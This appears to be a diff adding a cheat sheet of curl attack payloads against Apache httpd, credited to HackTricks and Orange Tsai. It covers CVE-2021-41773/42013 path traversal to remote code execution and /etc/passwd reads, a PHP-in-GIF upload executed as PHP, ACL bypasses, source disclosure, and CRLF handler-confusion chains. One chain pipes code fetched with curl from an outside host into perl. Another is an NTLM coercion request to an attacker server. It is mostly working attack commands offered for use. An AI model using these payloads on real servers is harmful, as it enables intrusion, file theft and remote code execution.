@@ -1,0 +1,38 @@
+# Apache Confusion Attacks + CVE payloads. Source: HackTricks (Orange Tsai). Version-gated — fingerprint first.
+
+## CVE-2021-41773 / 42013 (2.4.49/2.4.50) — path traversal -> LFI/RCE (needs mod_cgi for RCE)
+curl 'http://target/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh' --data 'echo Content-Type: text/plain; echo; id; uname'
+# LFI variant:
+curl 'http://target/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd'
+
+## .htaccess ErrorDocument LFI (ap_expr file(), AllowOverride FileInfo)
+# .htaccess:  ErrorDocument 404 %{file:/etc/passwd}
+curl -s 'http://target/~user/does-not-exist'
+
+## Filename/path truncation (%3F trims mod_rewrite) — read a sibling file
+curl 'http://target/user/orange%2Fsecret.yml%3F'
+
+## Mislead RewriteFlag -> execute an uploaded GIF-with-PHP as PHP
+# upload 1.gif containing:  GIF89a <?=`id`;>
+curl 'http://target/upload/1.gif%3fooo.php'
+
+## ACL bypass on a protected .php (PHP-FPM strips after ?)
+curl 'http://target/admin.php%3Fooo.php'
+
+## Source disclosure (append %3F)
+curl 'http://target/cgi-bin/download.cgi%3F'                       # CGI source
+curl 'http://target/var/www.local/config.php%3F' -H 'Host: static.local'   # PHP source cross-vhost
+
+## Handler Confusion via CGI local-redirect (needs CRLF-in-CGI-headers or SSRF w/ header control)
+# reach a local-only handler (server-status):
+#   http://target/cgi-bin/redir.cgi?r=http://%0d%0aLocation:/ooo %0d%0aContent-Type:server-status %0d%0a%0d%0a
+# FULL SSRF via proxy handler:
+#   ...Content-Type:proxy:\nhttp://example.com/%3F %0d%0a%0d%0a
+# PHP-FPM unix socket -> run a backdoor:
+#   ...Content-Type:proxy:unix:/run/php/php-fpm.sock|fcgi://127.0.0.1/tmp/ooo.php %0d%0a%0d%0a
+# RCE via pearcmd (official PHP docker image):
+#   ...Location:/ooo? %2b run-tests %2b -ui %2b $(curl${IFS}orange.tw/x|perl) %2b alltests.php %0d%0a
+#   Content-Type:proxy:unix:/run/php/php-fpm.sock|fcgi://127.0.0.1/usr/local/lib/php/pearcmd.php %0d%0a%0d%0a
+
+## Windows UNC / NTLM coercion (<=2.4.65, AllowEncodedSlashes On + MergeSlashes Off)
+curl 'http://target/%5C%5Cattacker-server/path/to'
